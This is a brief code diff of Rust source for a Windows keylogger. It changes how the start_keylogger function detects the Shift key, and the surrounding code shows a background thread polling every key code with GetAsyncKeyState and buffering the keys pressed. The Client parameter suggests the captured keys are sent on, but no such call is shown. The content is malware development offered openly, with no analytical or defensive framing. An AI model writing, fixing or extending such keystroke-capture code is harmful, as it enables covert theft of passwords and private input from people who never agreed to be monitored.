@@ -12,7 +12,7 @@ pub fn start_keylogger(client: Client) {
     let buf_clone = Arc::clone(&buffer);
 
     thread::spawn(move || loop {
-        let shift_down = unsafe { GetKeyState(VK_SHIFT.0 as i32) & 0x8000u16 != 0 };
+        let shift_down = unsafe { (GetKeyState(VK_SHIFT.0 as i32) as u16) & 0x8000 != 0 };
         for key in 8u8..=255u8 {
             unsafe {
                 if GetAsyncKeyState(key as i32) & 1 != 0 {
